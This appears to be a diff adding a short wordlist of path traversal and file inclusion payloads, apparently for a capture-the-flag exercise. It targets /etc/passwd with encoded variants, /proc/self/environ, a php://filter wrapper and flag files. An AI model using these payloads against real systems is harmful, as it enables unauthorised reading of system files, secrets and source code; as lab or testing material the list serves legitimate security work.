@@ -1,0 +1,13 @@
+../../../../etc/passwd
+/etc/passwd
+....//....//....//....//etc/passwd
+..%2f..%2f..%2f..%2fetc/passwd
+/challenge/flag.txt
+/flag
+/flag.txt
+/proc/self/environ
+/proc/self/cmdline
+php://filter/convert.base64-encode/resource=index.php
+/app/app.py
+/app/main.py
+/var/log/app/app.log
